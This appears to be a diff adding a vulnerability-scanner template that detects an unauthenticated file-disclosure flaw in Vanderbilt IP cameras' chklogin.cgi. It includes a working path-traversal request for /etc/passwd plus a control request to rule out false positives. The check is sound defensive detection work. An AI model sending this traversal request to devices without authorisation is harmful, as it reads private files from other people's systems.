@@ -1,0 +1,101 @@
+# Vanderbilt IP cameras — chklogin.cgi file disclosure
+#
+# Vanderbilt IP cameras (CCPW3025-IR, CVMW3025-IR) return the content of the file named by the
+# "file" parameter of chklogin.cgi, so any file of the camera can be read without logging in.
+#
+# Detection (QoD 75):
+#   1. GET /chklogin.cgi?file=<45 characters of ../>/etc/passwd answers 200 and its body holds a
+#      passwd root line.
+#   2. Control: the same traversal for a file that cannot exist must NOT carry the signature, so
+#      servers that return the same content for every file name are discarded.
+# Read-only: only a world-readable system file is requested.
+#
+# No CVE is assigned; CVSS is left unset.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_vanderbilt_ip_camera_lfi_nd_cred_disclosure_vuln.nasl
+# (GPL-2.0-only). Improvement over the NASL: it needs the Vanderbilt CPE detected first; this feed
+# probes the path directly, and adds a control request for an absent file.
+uid: 667baaf0-86df-412d-ac1b-acc07ba57e6f
+name: "Vanderbilt IP camera chklogin.cgi file disclosure"
+description: |
+  The chklogin.cgi script of Vanderbilt IP cameras (CCPW3025-IR, CVMW3025-IR) returns the content of
+  the file named by its file parameter, which lets a remote attacker read arbitrary files of the camera
+  without authentication.
+
+  This check requests chklogin.cgi with a ../ traversal to /etc/passwd and reports the vulnerability
+  when the reply is 200 and carries a passwd root line. A second request for a file name that cannot exist must
+  carry no such line; a server that returns the same content for every file name is not reported.
+  Only a world-readable system file is requested.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [vanderbilt, camera, file-read, cgi]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2016/gb_vanderbilt_ip_camera_lfi_nd_cred_disclosure_vuln.nasl (GPL-2.0-only)
+  - "https://www.exploit-db.com/exploits/39289"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ tok: "nc" + rand_hex(5) }
+    store_as: q
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: null}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: null}
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/chklogin.cgi?file=../../../../../../../../../../../../../../../etc/passwd"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: probe
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/chklogin.cgi?file=../../../../../../../../../../../../../../../etc/noctis-absent-{{q.tok}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'probe.status == 200 && type_of(probe.body) == "string" && ereg("(?m)^root:[^:\r\n]*:0:[01]:", probe.body)'
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(probe.body) == "string" { probe.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: probe.status == 200 && ctl.status > 0 && ereg("(?m)^root:[^:\\r\\n]*:0:[01]:", p)
+            && !ereg("(?m)^root:[^:\\r\\n]*:0:[01]:", c) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Vanderbilt IP camera chklogin.cgi file disclosure"
+        description: "chklogin.cgi with a ../ traversal to /etc/passwd returned the content of the passwd file, while the same request for a file that cannot exist returned none: the camera returns whatever file is named in the file parameter, so any file can be read without authentication."
+        remediation: "Install a firmware update that fixes chklogin.cgi, and restrict network access to the camera."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "chklogin.cgi?file=../../..//etc/passwd returned a passwd root line; the request for an absent file did not"
+      stop: true
